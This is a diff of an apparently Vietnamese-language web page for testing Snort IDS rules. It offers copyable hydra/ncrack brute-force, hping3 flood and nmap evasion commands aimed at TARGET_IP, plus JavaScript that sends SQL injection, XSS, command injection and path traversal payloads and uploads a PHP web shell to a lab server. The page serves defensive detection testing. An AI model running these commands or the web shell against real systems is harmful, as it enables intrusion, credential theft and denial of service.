-                <div class="cmd-box" onclick="copyCmd(this)">hydra -l admin -P /usr/share/wordlists/rockyou.txt ssh://TARGET_IP<span class="copy-hint">Click to copy</span></div>
-                <div class="cmd-box" onclick="copyCmd(this)">hydra -l admin -P /usr/share/wordlists/rockyou.txt ftp://TARGET_IP<span class="copy-hint">Click to copy</span></div>
-                <div class="cmd-box" onclick="copyCmd(this)">hydra -l admin -P /usr/share/wordlists/rockyou.txt rdp://TARGET_IP<span class="copy-hint">Click to copy</span></div>
-                <div class="cmd-box" onclick="copyCmd(this)">hydra -l admin -P /usr/share/wordlists/rockyou.txt telnet://TARGET_IP<span class="copy-hint">Click to copy</span></div>
-                
-                <div class="form-label" style="margin-top:16px;">📋 Lệnh test với Ncrack:</div>
-                <div class="cmd-box" onclick="copyCmd(this)">ncrack -p 22 --user admin -P passwords.txt TARGET_IP<span class="copy-hint">Click to copy</span></div>
-            </div>
-        </div>
 
-        <!-- ============ SENSITIVE DATA ============ -->
-        <div class="section" id="section-sensitive">
-            <div class="section-header">
-                <div class="section-icon purple">💳</div>
-                <div>
-                    <h2 class="section-title">Sensitive Data Exposure</h2>
-                    <p class="section-desc">Test rule phát hiện dữ liệu nhạy cảm trên HTTP (SID 1000047-1000049)</p>
+                <!-- Cleartext Password -->
+                <div class="card">
+                    <div class="card-header">
+                        <div class="card-title"><span class="emoji">🔓</span> Cleartext Password over HTTP</div>
+                        <span class="sid-tag high">SID:1000047</span>
+                    </div>
+                    <p class="card-desc">Form đăng nhập gửi password qua HTTP (không HTTPS), Snort sẽ phát hiện.</p>
+                    <div class="form-row">
+                        <div class="form-group">
+                            <label class="form-label">Username</label>
+                            <input class="form-input" id="cleartext-user" type="text" value="admin">
+                        </div>
+                        <div class="form-group">
+                            <label class="form-label">Password</label>
+                            <input class="form-input" id="cleartext-pass" type="text" value="SuperSecret123!">
+                        </div>
+                    </div>
+                    <button class="btn btn-danger" onclick="testCleartextPassword()">🔓 Send Cleartext Login</button>
+                    <div class="terminal" id="cleartext-output" style="display:none">
+                        <div class="terminal-header">
+                            <span class="terminal-dot red"></span><span class="terminal-dot yellow"></span><span
+                                class="terminal-dot green"></span>
+                            <span class="terminal-title">Response</span>
+                        </div>
+                        <div class="terminal-body"></div>
+                    </div>
+                </div>
+
+                <!-- Credit Card -->
+                <div class="card">
+                    <div class="card-header">
+                        <div class="card-title"><span class="emoji">💳</span> Credit Card Number in Traffic</div>
+                        <span class="sid-tag critical">SID:1000048</span>
+                    </div>
+                    <p class="card-desc">Form thanh toán gửi số thẻ tín dụng qua HTTP cleartext. Snort sẽ phát hiện
+                        pattern Visa.</p>
+                    <div class="form-row">
+                        <div class="form-group">
+                            <label class="form-label">Card Number (Visa test)</label>
+                            <input class="form-input" id="cc-number" type="text" value="4111111111111111">
+                        </div>
+                        <div class="form-group">
+                            <label class="form-label">Amount ($)</label>
+                            <input class="form-input" id="cc-amount" type="text" value="99.99">
+                        </div>
+                    </div>
+                    <button class="btn btn-danger" onclick="testCreditCard()">💳 Send Payment</button>
+                    <div class="terminal" id="cc-output" style="display:none">
+                        <div class="terminal-header">
+                            <span class="terminal-dot red"></span><span class="terminal-dot yellow"></span><span
+                                class="terminal-dot green"></span>
+                            <span class="terminal-title">Response</span>
+                        </div>
+                        <div class="terminal-body"></div>
+                    </div>
+                </div>
+
+                <!-- SSN -->
+                <div class="card">
+                    <div class="card-header">
+                        <div class="card-title"><span class="emoji">🆔</span> SSN in Traffic</div>
+                        <span class="sid-tag critical">SID:1000049</span>
+                    </div>
+                    <p class="card-desc">Gửi Social Security Number qua HTTP. Snort detect pattern XXX-XX-XXXX.</p>
+                    <div class="form-row">
+                        <div class="form-group">
+                            <label class="form-label">Full Name</label>
+                            <input class="form-input" id="ssn-name" type="text" value="John Doe">
+                        </div>
+                        <div class="form-group">
+                            <label class="form-label">SSN</label>
+                            <input class="form-input" id="ssn-number" type="text" value="123-45-6789">
+                        </div>
+                    </div>
+                    <button class="btn btn-danger" onclick="testSSN()">🆔 Send Profile</button>
+                    <div class="terminal" id="ssn-output" style="display:none">
+                        <div class="terminal-header">
+                            <span class="terminal-dot red"></span><span class="terminal-dot yellow"></span><span
+                                class="terminal-dot green"></span>
+                            <span class="terminal-title">Response</span>
+                        </div>
+                        <div class="terminal-body"></div>
+                    </div>
                 </div>
             </div>
 
-            <!-- Cleartext Password -->
-            <div class="card">
-                <div class="card-header">
-                    <div class="card-title"><span class="emoji">🔓</span> Cleartext Password over HTTP</div>
-                    <span class="sid-tag high">SID:1000047</span>
+            <!-- ============ DATA EXFILTRATION ============ -->
+            <div class="section" id="section-exfil">
+                <div class="section-header">
+                    <div class="section-icon orange">📡</div>
+                    <div>
+                        <h2 class="section-title">Data Exfiltration</h2>
+                        <p class="section-desc">Test rule phát hiện trích xuất dữ liệu (SID 1000037)</p>
+                    </div>
                 </div>
-                <p class="card-desc">Form đăng nhập gửi password qua HTTP (không HTTPS), Snort sẽ phát hiện.</p>
-                <div class="form-row">
+
+                <div class="card">
+                    <div class="card-header">
+                        <div class="card-title"><span class="emoji">📦</span> Large HTTP Upload</div>
+                        <span class="sid-tag high">SID:1000037</span>
+                    </div>
+                    <p class="card-desc">Gửi một lượng lớn dữ liệu qua POST request (&gt;10KB). Rule trigger khi &gt;5
+                        lần trong 60 giây.</p>
                     <div class="form-group">
-                        <label class="form-label">Username</label>
-                        <input class="form-input" id="cleartext-user" type="text" value="admin">
-                    </div>
-                    <div class="form-group">
-                        <label class="form-label">Password</label>
-                        <input class="form-input" id="cleartext-pass" type="text" value="SuperSecret123!">
-                    </div>
-                </div>
-                <button class="btn btn-danger" onclick="testCleartextPassword()">🔓 Send Cleartext Login</button>
-                <div class="terminal" id="cleartext-output" style="display:none">
-                    <div class="terminal-header">
-                        <span class="terminal-dot red"></span><span class="terminal-dot yellow"></span><span class="terminal-dot green"></span>
-                        <span class="terminal-title">Response</span>
-                    </div>
-                    <div class="terminal-body"></div>
-                </div>
-            </div>
-
-            <!-- Credit Card -->
-            <div class="card">
-                <div class="card-header">
-                    <div class="card-title"><span class="emoji">💳</span> Credit Card Number in Traffic</div>
-                    <span class="sid-tag critical">SID:1000048</span>
-                </div>
-                <p class="card-desc">Form thanh toán gửi số thẻ tín dụng qua HTTP cleartext. Snort sẽ phát hiện pattern Visa.</p>
-                <div class="form-row">
-                    <div class="form-group">
-                        <label class="form-label">Card Number (Visa test)</label>
-                        <input class="form-input" id="cc-number" type="text" value="4111111111111111">
-                    </div>
-                    <div class="form-group">
-                        <label class="form-label">Amount ($)</label>
-                        <input class="form-input" id="cc-amount" type="text" value="99.99">
-                    </div>
-                </div>
-                <button class="btn btn-danger" onclick="testCreditCard()">💳 Send Payment</button>
-                <div class="terminal" id="cc-output" style="display:none">
-                    <div class="terminal-header">
-                        <span class="terminal-dot red"></span><span class="terminal-dot yellow"></span><span class="terminal-dot green"></span>
-                        <span class="terminal-title">Response</span>
-                    </div>
-                    <div class="terminal-body"></div>
-                </div>
-            </div>
-
-            <!-- SSN -->
-            <div class="card">
-                <div class="card-header">
-                    <div class="card-title"><span class="emoji">🆔</span> SSN in Traffic</div>
-                    <span class="sid-tag critical">SID:1000049</span>
-                </div>
-                <p class="card-desc">Gửi Social Security Number qua HTTP. Snort detect pattern XXX-XX-XXXX.</p>
-                <div class="form-row">
-                    <div class="form-group">
-                        <label class="form-label">Full Name</label>
-                        <input class="form-input" id="ssn-name" type="text" value="John Doe">
-                    </div>
-                    <div class="form-group">
-                        <label class="form-label">SSN</label>
-                        <input class="form-input" id="ssn-number" type="text" value="123-45-6789">
-                    </div>
-                </div>
-                <button class="btn btn-danger" onclick="testSSN()">🆔 Send Profile</button>
-                <div class="terminal" id="ssn-output" style="display:none">
-                    <div class="terminal-header">
-                        <span class="terminal-dot red"></span><span class="terminal-dot yellow"></span><span class="terminal-dot green"></span>
-                        <span class="terminal-title">Response</span>
-                    </div>
-                    <div class="terminal-body"></div>
-                </div>
-            </div>
-        </div>
-
-        <!-- ============ DATA EXFILTRATION ============ -->
-        <div class="section" id="section-exfil">
-            <div class="section-header">
-                <div class="section-icon orange">📡</div>
-                <div>
-                    <h2 class="section-title">Data Exfiltration</h2>
-                    <p class="section-desc">Test rule phát hiện trích xuất dữ liệu (SID 1000037)</p>
-                </div>
-            </div>
-
-            <div class="card">
-                <div class="card-header">
-                    <div class="card-title"><span class="emoji">📦</span> Large HTTP Upload</div>
-                    <span class="sid-tag high">SID:1000037</span>
-                </div>
-                <p class="card-desc">Gửi một lượng lớn dữ liệu qua POST request (&gt;10KB). Rule trigger khi &gt;5 lần trong 60 giây.</p>
-                <div class="form-group">
-                    <label class="form-label">Data Size (KB)</label>
-                    <input class="form-input" id="exfil-size" type="number" value="15" min="1" max="100">
-                </div>
-                <div class="form-group">
-                    <label class="form-label">Số lần gửi</label>
-                    <input class="form-input" id="exfil-count" type="number" value="6" min="1" max="20">
-                </div>
-                <button class="btn btn-danger" onclick="testExfiltration()">📡 Start Exfiltration</button>
-                <div class="terminal" id="exfil-output" style="display:none">
-                    <div class="terminal-header">
-                        <span class="terminal-dot red"></span><span class="terminal-dot yellow"></span><span class="terminal-dot green"></span>
-                        <span class="terminal-title">Exfiltration Progress</span>
-                    </div>
-                    <div class="terminal-body"></div>
-                </div>
-            </div>
-        </div>
-
-        <!-- ============ NETWORK ATTACKS ============ -->
-        <div class="section" id="section-network">
-            <div class="section-header">
-                <div class="section-icon green">🌐</div>
-                <div>
-                    <h2 class="section-title">Network-Level Attacks</h2>
-                    <p class="section-desc">Các rule mạng cần test bằng công cụ command-line (Nmap, hping3, etc.)</p>
-                </div>
-            </div>
-
-            <div class="tools-grid">
-                <div class="tool-card">
-                    <div class="tool-card-icon">📡</div>
-                    <div class="tool-card-title">ICMP Ping</div>
-                    <div class="tool-card-sid">SID:1000001</div>
-                    <div class="tool-card-desc">Phát hiện ICMP Echo Request</div>
-                    <div class="cmd-box" onclick="copyCmd(this)">ping TARGET_IP<span class="copy-hint">Copy</span></div>
-                </div>
-
-                <div class="tool-card">
-                    <div class="tool-card-icon">🌊</div>
-                    <div class="tool-card-title">ICMP Flood</div>
-                    <div class="tool-card-sid">SID:1000002</div>
-                    <div class="tool-card-desc">Ping flood DDoS (>20 ping/5s)</div>
-                    <div class="cmd-box" onclick="copyCmd(this)">hping3 --icmp --flood TARGET_IP<span class="copy-hint">Copy</span></div>
-                </div>
-
-                <div class="tool-card">
-                    <div class="tool-card-icon">🔍</div>
-                    <div class="tool-card-title">SYN Scan</div>
-                    <div class="tool-card-sid">SID:1000003</div>
-                    <div class="tool-card-desc">TCP SYN port scan</div>
-                    <div class="cmd-box" onclick="copyCmd(this)">nmap -sS TARGET_IP<span class="copy-hint">Copy</span></div>
-                </div>
-
-                <div class="tool-card">
-                    <div class="tool-card-icon">⚡</div>
-                    <div class="tool-card-title">SYN Flood</div>
-                    <div class="tool-card-sid">SID:1000005</div>
-                    <div class="tool-card-desc">TCP SYN flood DDoS</div>
-                    <div class="cmd-box" onclick="copyCmd(this)">hping3 -S --flood -p 80 TARGET_IP<span class="copy-hint">Copy</span></div>
-                </div>
-
-                <div class="tool-card">
-                    <div class="tool-card-icon">📶</div>
-                    <div class="tool-card-title">ARP Scan</div>
-                    <div class="tool-card-sid">SID:1000004</div>
-                    <div class="tool-card-desc">ARP discovery scan</div>
-                    <div class="cmd-box" onclick="copyCmd(this)">nmap -PR TARGET_SUBNET<span class="copy-hint">Copy</span></div>
-                </div>
-
-                <div class="tool-card">
-                    <div class="tool-card-icon">📨</div>
-                    <div class="tool-card-title">UDP Scan</div>
-                    <div class="tool-card-sid">SID:1000006</div>
-                    <div class="tool-card-desc">UDP port scan</div>
-                    <div class="cmd-box" onclick="copyCmd(this)">nmap -sU TARGET_IP<span class="copy-hint">Copy</span></div>
-                </div>
-
-                <div class="tool-card">
-                    <div class="tool-card-icon">⭕</div>
-                    <div class="tool-card-title">Null Scan</div>
-                    <div class="tool-card-sid">SID:1000007</div>
-                    <div class="tool-card-desc">TCP Null scan (no flags)</div>
-                    <div class="cmd-box" onclick="copyCmd(this)">nmap -sN TARGET_IP<span class="copy-hint">Copy</span></div>
-                </div>
-
-                <div class="tool-card">
-                    <div class="tool-card-icon">🏁</div>
-                    <div class="tool-card-title">FIN Scan</div>
-                    <div class="tool-card-sid">SID:1000008</div>
-                    <div class="tool-card-desc">TCP FIN scan</div>
-                    <div class="cmd-box" onclick="copyCmd(this)">nmap -sF TARGET_IP<span class="copy-hint">Copy</span></div>
-                </div>
-
-                <div class="tool-card">
-                    <div class="tool-card-icon">🎄</div>
-                    <div class="tool-card-title">XMAS Scan</div>
-                    <div class="tool-card-sid">SID:1000009</div>
-                    <div class="tool-card-desc">TCP XMAS scan (FIN+PSH+URG)</div>
-                    <div class="cmd-box" onclick="copyCmd(this)">nmap -sX TARGET_IP<span class="copy-hint">Copy</span></div>
-                </div>
-
-                <div class="tool-card">
-                    <div class="tool-card-icon">📬</div>
-                    <div class="tool-card-title">Maimon Scan</div>
-                    <div class="tool-card-sid">SID:1000010</div>
-                    <div class="tool-card-desc">TCP Maimon scan (FIN+ACK)</div>
-                    <div class="cmd-box" onclick="copyCmd(this)">nmap -sM TARGET_IP<span class="copy-hint">Copy</span></div>
-                </div>
-
-                <div class="tool-card">
-                    <div class="tool-card-icon">✅</div>
-                    <div class="tool-card-title">ACK Scan</div>
-                    <div class="tool-card-sid">SID:1000011</div>
-                    <div class="tool-card-desc">TCP ACK scan (firewall test)</div>
-                    <div class="cmd-box" onclick="copyCmd(this)">nmap -sA TARGET_IP<span class="copy-hint">Copy</span></div>
-                </div>
-
-                <div class="tool-card">
-                    <div class="tool-card-icon">🧩</div>
-                    <div class="tool-card-title">Fragmentation Attack</div>
-                    <div class="tool-card-sid">SID:1000052</div>
-                    <div class="tool-card-desc">Tiny fragment evasion</div>
-                    <div class="cmd-box" onclick="copyCmd(this)">nmap -f --mtu 8 TARGET_IP<span class="copy-hint">Copy</span></div>
-                </div>
-            </div>
-        </div>
-
-        <!-- ============ DDOS ============ -->
-        <div class="section" id="section-ddos">
-            <div class="section-header">
-                <div class="section-icon red">💥</div>
-                <div>
-                    <h2 class="section-title">DDoS Testing</h2>
-                    <p class="section-desc">Test rule phát hiện DDoS (SID 1000002, 1000005, 1000042)</p>
-                </div>
-            </div>
-
-            <!-- HTTP Flood -->
-            <div class="card">
-                <div class="card-header">
-                    <div class="card-title"><span class="emoji">🌊</span> HTTP Flood (từ browser)</div>
-                    <span class="sid-tag critical">SID:1000042</span>
-                </div>
-                <p class="card-desc">Gửi hàng loạt GET request đến server. Rule trigger khi &gt;200 request trong 10 giây.</p>
-                <div class="form-row">
-                    <div class="form-group">
-                        <label class="form-label">Số request</label>
-                        <input class="form-input" id="flood-count" type="number" value="250" min="50" max="1000">
+                        <label class="form-label">Data Size (KB)</label>
+                        <input class="form-input" id="exfil-size" type="number" value="15" min="1" max="100">
                     </div>
                     <div class="form-group">
-                        <label class="form-label">Endpoint</label>
-                        <input class="form-input" id="flood-endpoint" type="text" value="/api/status">
+                        <label class="form-label">Số lần gửi</label>
+                        <input class="form-input" id="exfil-count" type="number" value="6" min="1" max="20">
                     </div>
-                </div>
-                <button class="btn btn-danger" onclick="testHTTPFlood()">💥 Start HTTP Flood</button>
-                <div class="terminal" id="flood-output" style="display:none">
-                    <div class="terminal-header">
-                        <span class="terminal-dot red"></span><span class="terminal-dot yellow"></span><span class="terminal-dot green"></span>
-                        <span class="terminal-title">Flood Progress</span>
+                    <button class="btn btn-danger" onclick="testExfiltration()">📡 Start Exfiltration</button>
+                    <div class="terminal" id="exfil-output" style="display:none">
+                        <div class="terminal-header">
+                            <span class="terminal-dot red"></span><span class="terminal-dot yellow"></span><span
+                                class="terminal-dot green"></span>
+                            <span class="terminal-title">Exfiltration Progress</span>
+                        </div>
+                        <div class="terminal-body"></div>
                     </div>
-                    <div class="terminal-body"></div>
                 </div>
             </div>
 
-            <!-- Network DDoS commands -->
-            <div class="card">
-                <div class="card-header">
-                    <div class="card-title"><span class="emoji">⚡</span> Network DDoS (CLI tools)</div>
-                    <span class="sid-tag critical">SID:1000002 / 1000005</span>
+            <!-- ============ NETWORK ATTACKS ============ -->
+            <div class="section" id="section-network">
+                <div class="section-header">
+                    <div class="section-icon green">🌐</div>
+                    <div>
+                        <h2 class="section-title">Network-Level Attacks</h2>
+                        <p class="section-desc">Các rule mạng cần test bằng công cụ command-line (Nmap, hping3, etc.)
+                        </p>
+                    </div>
                 </div>
-                <p class="card-desc">Sử dụng hping3 hoặc các công cụ tương tự để test DDoS ở tầng mạng:</p>
-                <div class="cmd-box" onclick="copyCmd(this)">hping3 --icmp --flood TARGET_IP<span class="copy-hint">Copy</span></div>
-                <div class="cmd-box" onclick="copyCmd(this)">hping3 -S --flood -V -p 80 TARGET_IP<span class="copy-hint">Copy</span></div>
-                <div class="cmd-box" onclick="copyCmd(this)">hping3 --udp --flood -p 53 TARGET_IP<span class="copy-hint">Copy</span></div>
+
+                <div class="tools-grid">
+                    <div class="tool-card">
+                        <div class="tool-card-icon">📡</div>
+                        <div class="tool-card-title">ICMP Ping</div>
+                        <div class="tool-card-sid">SID:1000001</div>
+                        <div class="tool-card-desc">Phát hiện ICMP Echo Request</div>
+                        <div class="cmd-box" onclick="copyCmd(this)">ping TARGET_IP<span class="copy-hint">Copy</span>
+                        </div>
+                    </div>
+
+                    <div class="tool-card">
+                        <div class="tool-card-icon">🌊</div>
+                        <div class="tool-card-title">ICMP Flood</div>
+                        <div class="tool-card-sid">SID:1000002</div>
+                        <div class="tool-card-desc">Ping flood DDoS (>20 ping/5s)</div>
+                        <div class="cmd-box" onclick="copyCmd(this)">hping3 --icmp --flood TARGET_IP<span
+                                class="copy-hint">Copy</span></div>
+                    </div>
+
+                    <div class="tool-card">
+                        <div class="tool-card-icon">🔍</div>
+                        <div class="tool-card-title">SYN Scan</div>
+                        <div class="tool-card-sid">SID:1000003</div>
+                        <div class="tool-card-desc">TCP SYN port scan</div>
+                        <div class="cmd-box" onclick="copyCmd(this)">nmap -sS TARGET_IP<span
+                                class="copy-hint">Copy</span></div>
+                    </div>
+
+                    <div class="tool-card">
+                        <div class="tool-card-icon">⚡</div>
+                        <div class="tool-card-title">SYN Flood</div>
+                        <div class="tool-card-sid">SID:1000005</div>
+                        <div class="tool-card-desc">TCP SYN flood DDoS</div>
+                        <div class="cmd-box" onclick="copyCmd(this)">hping3 -S --flood -p 80 TARGET_IP<span
+                                class="copy-hint">Copy</span></div>
+                    </div>
+
+                    <div class="tool-card">
+                        <div class="tool-card-icon">📶</div>
+                        <div class="tool-card-title">ARP Scan</div>
+                        <div class="tool-card-sid">SID:1000004</div>
+                        <div class="tool-card-desc">ARP discovery scan</div>
+                        <div class="cmd-box" onclick="copyCmd(this)">nmap -PR TARGET_SUBNET<span
+                                class="copy-hint">Copy</span></div>
+                    </div>
+
+                    <div class="tool-card">
+                        <div class="tool-card-icon">📨</div>
+                        <div class="tool-card-title">UDP Scan</div>
+                        <div class="tool-card-sid">SID:1000006</div>
+                        <div class="tool-card-desc">UDP port scan</div>
+                        <div class="cmd-box" onclick="copyCmd(this)">nmap -sU TARGET_IP<span
+                                class="copy-hint">Copy</span></div>
+                    </div>
+
+                    <div class="tool-card">
+                        <div class="tool-card-icon">⭕</div>
+                        <div class="tool-card-title">Null Scan</div>
+                        <div class="tool-card-sid">SID:1000007</div>
+                        <div class="tool-card-desc">TCP Null scan (no flags)</div>
+                        <div class="cmd-box" onclick="copyCmd(this)">nmap -sN TARGET_IP<span
+                                class="copy-hint">Copy</span></div>
+                    </div>
+
+                    <div class="tool-card">
+                        <div class="tool-card-icon">🏁</div>
+                        <div class="tool-card-title">FIN Scan</div>
+                        <div class="tool-card-sid">SID:1000008</div>
+                        <div class="tool-card-desc">TCP FIN scan</div>
+                        <div class="cmd-box" onclick="copyCmd(this)">nmap -sF TARGET_IP<span
+                                class="copy-hint">Copy</span></div>
+                    </div>
+
+                    <div class="tool-card">
+                        <div class="tool-card-icon">🎄</div>
+                        <div class="tool-card-title">XMAS Scan</div>
+                        <div class="tool-card-sid">SID:1000009</div>
+                        <div class="tool-card-desc">TCP XMAS scan (FIN+PSH+URG)</div>
+                        <div class="cmd-box" onclick="copyCmd(this)">nmap -sX TARGET_IP<span
+                                class="copy-hint">Copy</span></div>
+                    </div>
+
+                    <div class="tool-card">
+                        <div class="tool-card-icon">📬</div>
+                        <div class="tool-card-title">Maimon Scan</div>
+                        <div class="tool-card-sid">SID:1000010</div>
+                        <div class="tool-card-desc">TCP Maimon scan (FIN+ACK)</div>
+                        <div class="cmd-box" onclick="copyCmd(this)">nmap -sM TARGET_IP<span
+                                class="copy-hint">Copy</span></div>
+                    </div>
+
+                    <div class="tool-card">
+                        <div class="tool-card-icon">✅</div>
+                        <div class="tool-card-title">ACK Scan</div>
+                        <div class="tool-card-sid">SID:1000011</div>
+                        <div class="tool-card-desc">TCP ACK scan (firewall test)</div>
+                        <div class="cmd-box" onclick="copyCmd(this)">nmap -sA TARGET_IP<span
+                                class="copy-hint">Copy</span></div>
+                    </div>
+
+                    <div class="tool-card">
+                        <div class="tool-card-icon">🧩</div>
+                        <div class="tool-card-title">Fragmentation Attack</div>
+                        <div class="tool-card-sid">SID:1000052</div>
+                        <div class="tool-card-desc">Tiny fragment evasion</div>
+                        <div class="cmd-box" onclick="copyCmd(this)">nmap -f --mtu 8 TARGET_IP<span
+                                class="copy-hint">Copy</span></div>
+                    </div>
+                </div>
             </div>
-        </div>
 
-    </main>
-</div>
+            <!-- ============ DDOS ============ -->
+            <div class="section" id="section-ddos">
+                <div class="section-header">
+                    <div class="section-icon red">💥</div>
+                    <div>
+                        <h2 class="section-title">DDoS Testing</h2>
+                        <p class="section-desc">Test rule phát hiện DDoS (SID 1000002, 1000005, 1000042)</p>
+                    </div>
+                </div>
 
-<!-- Toast Notification -->
-<div class="toast" id="toast"></div>
+                <!-- HTTP Flood -->
+                <div class="card">
+                    <div class="card-header">
+                        <div class="card-title"><span class="emoji">🌊</span> HTTP Flood (từ browser)</div>
+                        <span class="sid-tag critical">SID:1000042</span>
+                    </div>
+                    <p class="card-desc">Gửi hàng loạt GET request đến server. Rule trigger khi &gt;200 request trong 10
+                        giây.</p>
+                    <div class="form-row">
+                        <div class="form-group">
+                            <label class="form-label">Số request</label>
+                            <input class="form-input" id="flood-count" type="number" value="250" min="50" max="1000">
+                        </div>
+                        <div class="form-group">
+                            <label class="form-label">Endpoint</label>
+                            <input class="form-input" id="flood-endpoint" type="text" value="/api/status">
+                        </div>
+                    </div>
+                    <button class="btn btn-danger" onclick="testHTTPFlood()">💥 Start HTTP Flood</button>
+                    <div class="terminal" id="flood-output" style="display:none">
+                        <div class="terminal-header">
+                            <span class="terminal-dot red"></span><span class="terminal-dot yellow"></span><span
+                                class="terminal-dot green"></span>
+                            <span class="terminal-title">Flood Progress</span>
+                        </div>
+                        <div class="terminal-body"></div>
+                    </div>
+                </div>
 
-<script>
-// ============================================
-// NAVIGATION
-// ============================================
-function showSection(sectionId) {
-    document.querySelectorAll('.section').forEach(s => s.classList.remove('active'));
-    document.querySelectorAll('.nav-item').forEach(n => n.classList.remove('active'));
+                <!-- Network DDoS commands -->
+                <div class="card">
+                    <div class="card-header">
+                        <div class="card-title"><span class="emoji">⚡</span> Network DDoS (CLI tools)</div>
+                        <span class="sid-tag critical">SID:1000002 / 1000005</span>
+                    </div>
+                    <p class="card-desc">Sử dụng hping3 hoặc các công cụ tương tự để test DDoS ở tầng mạng:</p>
+                    <div class="cmd-box" onclick="copyCmd(this)">hping3 --icmp --flood TARGET_IP<span
+                            class="copy-hint">Copy</span></div>
+                    <div class="cmd-box" onclick="copyCmd(this)">hping3 -S --flood -V -p 80 TARGET_IP<span
+                            class="copy-hint">Copy</span></div>
+                    <div class="cmd-box" onclick="copyCmd(this)">hping3 --udp --flood -p 53 TARGET_IP<span
+                            class="copy-hint">Copy</span></div>
+                </div>
+            </div>
 
-    document.getElementById('section-' + sectionId).classList.add('active');
-    document.querySelector(`.nav-item[data-section="${sectionId}"]`).classList.add('active');
+        </main>
+    </div>
 
-    window.scrollTo({ top: 0, behavior: 'smooth' });
-}
+    <!-- Toast Notification -->
+    <div class="toast" id="toast"></div>
 
-// ============================================
-// UTILITY
-// ============================================
-function fillInput(inputId, value) {
-    document.getElementById(inputId).value = value;
-    showToast('Payload loaded!', 'info');
-}
+    <script>
+        // ============================================
+        // NAVIGATION
+        // ============================================
+        function showSection(sectionId) {
+            document.querySelectorAll('.section').forEach(s => s.classList.remove('active'));
+            document.querySelectorAll('.nav-item').forEach(n => n.classList.remove('active'));
 
-function showOutput(outputId, data, isError = false) {
-    const container = document.getElementById(outputId);
-    container.style.display = 'block';
-    const body = container.querySelector('.terminal-body');
-    body.className = 'terminal-body' + (isError ? ' error' : '');
-    body.textContent = typeof data === 'string' ? data : JSON.stringify(data, null, 2);
-    container.scrollIntoView({ behavior: 'smooth', block: 'nearest' });
-}
+            document.getElementById('section-' + sectionId).classList.add('active');
+            document.querySelector(`.nav-item[data-section="${sectionId}"]`).classList.add('active');
 
-function appendOutput(outputId, text) {
-    const container = document.getElementById(outputId);
-    container.style.display = 'block';
-    const body = container.querySelector('.terminal-body');
-    body.textContent += text + '\n';
-    body.scrollTop = body.scrollHeight;
-}
-
-function showToast(message, type = 'info') {
-    const toast = document.getElementById('toast');
-    const icons = { success: '✅', error: '❌', info: 'ℹ️' };
-    toast.className = 'toast ' + type;
-    toast.innerHTML = `${icons[type] || '📌'} ${message}`;
-    toast.classList.add('show');
-    setTimeout(() => toast.classList.remove('show'), 3000);
-}
-
-function copyCmd(el) {
-    const text = el.textContent.replace('Click to copy', '').replace('Copy', '').trim();
-    navigator.clipboard.writeText(text).then(() => showToast('Copied: ' + text, 'success'));
-}
-
-function updateFilename(input) {
-    const label = document.getElementById('upload-filename');
-    label.textContent = input.files[0] ? `📎 ${input.files[0].name} (${(input.files[0].size/1024).toFixed(1)} KB)` : 'Click để chọn file';
-}
-
-// ============================================
-// API CALLS
-// ============================================
-
-// SQL Injection GET
-async function testSQLi(inputId, outputId) {
-    const query = document.getElementById(inputId).value;
-    if (!query) return showToast('Vui lòng nhập payload!', 'error');
-    try {
-        const res = await fetch('/api/search?q=' + encodeURIComponent(query));
-        const data = await res.json();
-        showOutput(outputId, data);
-        showToast('SQLi payload sent!', 'success');
-    } catch (e) {
-        showOutput(outputId, 'Error: ' + e.message, true);
-    }
-}
-
-// SQL Injection POST
-async function testSQLiPost(inputId, outputId) {
-    const query = document.getElementById(inputId).value;
-    if (!query) return showToast('Vui lòng nhập payload!', 'error');
-    try {
-        const res = await fetch('/api/search', {
-            method: 'POST',
-            headers: { 'Content-Type': 'application/json' },
-            body: JSON.stringify({ query })
-        });
-        const data = await res.json();
-        showOutput(outputId, data);
-        showToast('SQLi POST payload sent!', 'success');
-    } catch (e) {
-        showOutput(outputId, 'Error: ' + e.message, true);
-    }
-}
-
-// XSS
-async function testXSS(inputId, outputId) {
-    const input = document.getElementById(inputId).value;
-    if (!input) return showToast('Vui lòng nhập payload!', 'error');
-    try {
-        const res = await fetch('/api/reflect?input=' + encodeURIComponent(input));
-        const text = await res.text();
-        showOutput(outputId, text);
-        showToast('XSS payload sent!', 'success');
-    } catch (e) {
-        showOutput(outputId, 'Error: ' + e.message, true);
-    }
-}
-
-// Command Injection
-async function testCmdI(inputId, outputId) {
-    const host = document.getElementById(inputId).value;
-    if (!host) return showToast('Vui lòng nhập host!', 'error');
-    showOutput(outputId, '⏳ Executing command... please wait...');
-    try {
-        const res = await fetch('/api/ping?host=' + encodeURIComponent(host));
-        const data = await res.json();
-        showOutput(outputId, data);
-        showToast('Command executed!', 'success');
-    } catch (e) {
-        showOutput(outputId, 'Error: ' + e.message, true);
-    }
-}
-
-// DNS Lookup
-async function testDNS(inputId, outputId) {
-    const domain = document.getElementById(inputId).value;
-    if (!domain) return showToast('Vui lòng nhập domain!', 'error');
-    showOutput(outputId, '⏳ Resolving DNS...');
-    try {
-        const res = await fetch('/api/dns?domain=' + encodeURIComponent(domain));
-        const data = await res.json();
-        showOutput(outputId, data);
-        showToast('DNS lookup done!', 'success');
-    } catch (e) {
-        showOutput(outputId, 'Error: ' + e.message, true);
-    }
-}
-
-// Path Traversal
-async function testTraversal(inputId, outputId) {
-    const name = document.getElementById(inputId).value;
-    if (!name) return showToast('Vui lòng nhập filename!', 'error');
-    try {
-        const res = await fetch('/api/file?name=' + encodeURIComponent(name));
-        const data = await res.json();
-        showOutput(outputId, data);
-        showToast('File read attempt sent!', 'success');
-    } catch (e) {
-        showOutput(outputId, 'Error: ' + e.message, true);
-    }
-}
-
-// File Upload
-async function uploadFile(outputId) {
-    const fileInput = document.getElementById('file-input');
-    if (!fileInput.files[0]) return showToast('Vui lòng chọn file!', 'error');
-    const formData = new FormData();
-    formData.append('file', fileInput.files[0]);
-    try {
-        const res = await fetch('/api/upload', { method: 'POST', body: formData });
-        const data = await res.json();
-        showOutput(outputId, data);
-        showToast('File uploaded!', 'success');
-    } catch (e) {
-        showOutput(outputId, 'Error: ' + e.message, true);
-    }
-}
-
-// Web Shell Upload
-async function uploadWebShell(outputId) {
-    const shellCode = '<?php echo shell_exec($_GET["cmd"]); ?>';
-    const blob = new Blob([shellCode], { type: 'application/x-php' });
-    const file = new File([blob], 'shell.php', { type: 'application/x-php' });
-    const formData = new FormData();
-    formData.append('file', file);
-    try {
-        const res = await fetch('/api/upload', { method: 'POST', body: formData });
-        const data = await res.json();
-        showOutput(outputId, data);
-        showToast('Web shell uploaded! 🐚', 'success');
-    } catch (e) {
-        showOutput(outputId, 'Error: ' + e.message, true);
